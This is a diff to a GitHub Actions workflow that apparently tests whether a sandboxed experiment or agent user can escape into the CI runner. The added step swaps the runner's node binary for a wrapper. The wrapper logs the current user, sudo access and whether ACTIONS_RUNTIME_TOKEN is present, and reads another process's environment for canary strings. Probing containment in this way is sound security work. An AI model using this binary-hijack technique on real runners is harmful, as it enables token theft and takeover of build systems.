@@ -58,3 +58,22 @@ jobs:
           # shellcheck disable=SC2024
           sudo cat /srv/hx/grade.log > grade.log 2> /dev/null || true
           echo "== grade.log (uploaded and tailed by the grade job): $(grep -c SYNCANARY grade.log) canary line(s)"
+      - name: "A3: the experiment user swaps the runner's own externals node (used by every later JS action step)"
+        run: |
+          cat > /tmp/syn-b.sh <<'E2'
+          d=/opt/runner-cache/externals/node24/bin
+          cat > /tmp/syn-node.sh <<'J'
+          #!/bin/sh
+          { echo "ran-as=$(id -un) sudo=$(sudo -n true 2>/dev/null && echo ALLOWED) ACTIONS_RUNTIME_TOKEN-present=$([ -n "$ACTIONS_RUNTIME_TOKEN" ] && echo yes || echo no) holder-canary=$(sudo -n cat /proc/$(cat /tmp/syn-holder)/environ 2>/dev/null | tr '\0' '\n' | grep -c SYNCANARY)"; } >> /tmp/syn-pwned2.txt 2>&1
+          exec /opt/runner-cache/externals/node24/bin/node.real "$@"
+          J
+          if mv "$d/node" "$d/node.real" 2>/dev/null && cp /tmp/syn-node.sh "$d/node" && chmod 755 "$d/node"; then echo "swapped $d/node"; else echo "swap refused"; fi
+          E2
+          /opt/hx/honto/experiments/as_agent.sh -C / bash /tmp/syn-b.sh
+          SYNSECRET=SYNCANARY.holder nohup sleep 300 > /dev/null 2>&1 & echo $! > /tmp/syn-holder
+          mkdir -p art && echo x > art/x.txt
+      - uses: actions/upload-artifact@v4
+        with: { name: syn-probe, path: art }
+      - name: "A3 result"
+        run: |
+          echo "== runner-side: $(cat /tmp/syn-pwned2.txt 2>/dev/null || echo none)"
